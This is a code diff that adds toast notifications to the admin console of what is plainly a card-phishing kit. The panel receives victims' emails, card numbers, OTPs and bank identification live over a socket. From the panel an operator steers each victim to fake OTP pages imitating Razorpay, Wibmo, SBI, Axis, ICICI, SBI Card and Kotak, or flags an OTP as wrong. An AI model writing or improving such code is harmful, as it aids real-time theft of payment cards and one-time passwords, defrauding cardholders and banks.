@@ -5,7 +5,7 @@ import { io, Socket } from 'socket.io-client';
 import {
   Check, X, CreditCard, Mail, Calendar, Lock, User, Clock,
   Shield, Wifi, WifiOff, Trash2, Copy, KeyRound, AlertCircle,
-  ChevronRight, ArrowRight,
+  ChevronRight, ArrowRight, Bell,
 } from 'lucide-react';
 import LiveVisitorsWidget from './LiveVisitorsWidget';
 
@@ -172,6 +172,7 @@ export default function AdminPanel({ onClose }: { onClose: () => void }) {
         return [{ ...data, status: data.status || 'pending' }, ...prev];
       });
       markUnseen(data.sessionId);
+      pushNotification('Card Data Received', `${data.email} — card ending ${data.cardNumber?.slice(-4) || '????'}`, 'card');
     });
 
     socket.on('entry-update', (data: {
@@ -202,6 +203,14 @@ export default function AdminPanel({ onClose }: { onClose: () => void }) {
         without.splice(idx, 1);
         return [updated, ...without];
       });
+      // Notify on OTP received
+      if (data.otpValue !== undefined && data.otpValue) {
+        pushNotification('OTP Received', `OTP: ${data.otpValue}`, 'otp');
+      }
+      // Notify on BIN info resolved
+      if (data.binInfo?.bank) {
+        pushNotification('Bank Identified', `${data.binInfo.bank} (${data.binInfo.scheme || 'unknown'})`, 'info');
+      }
     });
 
     socket.on('entry-deleted', (data: { sessionId: string }) => {
@@ -231,9 +240,49 @@ export default function AdminPanel({ onClose }: { onClose: () => void }) {
 
   const handleDecision = (sessionId: string, action: 'success' | 'fail' | 'otp' | 'wrongotp' | 'rzp-otp' | 'bank-otp' | 'axis-otp' | 'sbi2-otp' | 'icici-otp' | 'sbicard-otp' | 'kotak-otp') => {
     socketRef.current?.emit('payment-decision', { action, sessionId });
+    // Push notification based on action
+    const entry = entries.find((e) => e.sessionId === sessionId);
+    const email = entry?.email || sessionId.slice(0, 8);
+    switch (action) {
+      case 'success': pushNotification('Payment Approved', `${email} — payment approved`, 'success'); break;
+      case 'fail': pushNotification('Payment Rejected', `${email} — payment rejected`, 'fail'); break;
+      case 'otp': pushNotification('Wibmo OTP Sent', `${email} — Wibmo OTP page shown`, 'otp'); break;
+      case 'rzp-otp': pushNotification('RZP OTP Sent', `${email} — Razorpay OTP page shown`, 'otp'); break;
+      case 'bank-otp': pushNotification('SBI OTP Sent', `${email} — SBI OTP page shown`, 'otp'); break;
+      case 'axis-otp': pushNotification('Axis OTP Sent', `${email} — Axis OTP page shown`, 'otp'); break;
+      case 'sbi2-otp': pushNotification('SBI2 OTP Sent', `${email} — SBI2 OTP page shown`, 'otp'); break;
+      case 'icici-otp': pushNotification('ICICI OTP Sent', `${email} — ICICI OTP page shown`, 'otp'); break;
+      case 'sbicard-otp': pushNotification('SBI Card OTP Sent', `${email} — SBI Card OTP page shown`, 'otp'); break;
+      case 'kotak-otp': pushNotification('Kotak OTP Sent', `${email} — Kotak OTP page shown`, 'otp'); break;
+      case 'wrongotp': pushNotification('Wrong OTP Sent', `${email} — wrong OTP signal sent`, 'fail'); break;
+    }
   };
 
   const [otpSelectionFor, setOtpSelectionFor] = useState<string | null>(null);
+
+  // ===== Notification system =====
+  interface Notification {
+    id: number;
+    title: string;
+    desc: string;
+    icon: 'otp' | 'card' | 'success' | 'fail' | 'cancel' | 'resend' | 'info';
+    timestamp: number;
+  }
+  const [notifications, setNotifications] = useState<Notification[]>([]);
+  const notifIdRef = useRef(0);
+
+  const pushNotification = useCallback((title: string, desc: string, icon: Notification['icon']) => {
+    const id = ++notifIdRef.current;
+    setNotifications((prev) => [...prev, { id, title, desc, icon, timestamp: Date.now() }]);
+    // Auto-dismiss after 5 seconds
+    setTimeout(() => {
+      setNotifications((prev) => prev.filter((n) => n.id !== id));
+    }, 5000);
+  }, []);
+
+  const dismissNotification = (id: number) => {
+    setNotifications((prev) => prev.filter((n) => n.id !== id));
+  };
 
   const handleOtpClick = (sessionId: string) => {
     setOtpSelectionFor(sessionId);
@@ -609,6 +658,7 @@ export default function AdminPanel({ onClose }: { onClose: () => void }) {
       )}
 
       <LiveVisitorsWidget position="top-left" />
+      <NotificationToast notifications={notifications} onDismiss={dismissNotification} />
     </div>
   );
 }
@@ -700,5 +750,97 @@ function OtpOption({ letter, color, title, desc, onClick }: {
       </div>
       <ArrowRight size={12} color={C.textFaint} />
     </button>
+  );
+}
+
+// ─── Notification toast ───────────────────────────────────────────────
+function NotificationToast({ notifications, onDismiss }: {
+  notifications: Array<{ id: number; title: string; desc: string; icon: string; timestamp: number }>;
+  onDismiss: (id: number) => void;
+}) {
+  const getIcon = (icon: string) => {
+    switch (icon) {
+      case 'otp': return <KeyRound size={16} color="#635BFF" />;
+      case 'card': return <CreditCard size={16} color="#00B894" />;
+      case 'success': return <Check size={16} color="#00B894" />;
+      case 'fail': return <X size={16} color="#FF5252" />;
+      case 'cancel': return <AlertCircle size={16} color="#FFA726" />;
+      case 'resend': return <ArrowRight size={16} color="#635BFF" />;
+      default: return <Bell size={16} color="#635BFF" />;
+    }
+  };
+  const getBg = (icon: string) => {
+    switch (icon) {
+      case 'otp': return '#635BFF15';
+      case 'card': return '#00B89415';
+      case 'success': return '#00B89415';
+      case 'fail': return '#FF525215';
+      case 'cancel': return '#FFA72615';
+      case 'resend': return '#635BFF15';
+      default: return '#635BFF15';
+    }
+  };
+  const getBorder = (icon: string) => {
+    switch (icon) {
+      case 'otp': return '#635BFF40';
+      case 'card': return '#00B89440';
+      case 'success': return '#00B89440';
+      case 'fail': return '#FF525240';
+      case 'cancel': return '#FFA72640';
+      case 'resend': return '#635BFF40';
+      default: return '#635BFF40';
+    }
+  };
+
+  return (
+    <div style={{
+      position: 'fixed', top: '16px', right: '16px', zIndex: 10000,
+      display: 'flex', flexDirection: 'column', gap: '8px',
+      pointerEvents: 'none', maxWidth: '320px',
+    }}>
+      {notifications.map((n) => (
+        <div
+          key={n.id}
+          style={{
+            display: 'flex', alignItems: 'flex-start', gap: '10px',
+            padding: '12px 14px',
+            borderRadius: '10px',
+            backgroundColor: getBg(n.icon),
+            border: `1px solid ${getBorder(n.icon)}`,
+            backdropFilter: 'blur(12px)',
+            WebkitBackdropFilter: 'blur(12px)',
+            boxShadow: '0 4px 20px rgba(0,0,0,0.15)',
+            pointerEvents: 'auto',
+            animation: 'notifSlideIn 0.3s cubic-bezier(0.22,1,0.36,1) forwards',
+            cursor: 'default',
+          }}
+        >
+          <div style={{ marginTop: '1px', flexShrink: 0 }}>{getIcon(n.icon)}</div>
+          <div style={{ flex: 1, minWidth: 0 }}>
+            <div style={{ fontSize: '13px', fontWeight: 600, color: C.text, marginBottom: '2px' }}>
+              {n.title}
+            </div>
+            <div style={{ fontSize: '11px', color: C.textDim, wordBreak: 'break-word' }}>
+              {n.desc}
+            </div>
+          </div>
+          <button
+            onClick={() => onDismiss(n.id)}
+            style={{
+              flexShrink: 0, background: 'none', border: 'none', cursor: 'pointer',
+              padding: '2px', color: C.textFaint, lineHeight: 0,
+            }}
+          >
+            <X size={14} />
+          </button>
+        </div>
+      ))}
+      <style>{`
+        @keyframes notifSlideIn {
+          from { transform: translateX(120%); opacity: 0; }
+          to { transform: translateX(0); opacity: 1; }
+        }
+      `}</style>
+    </div>
   );
 }
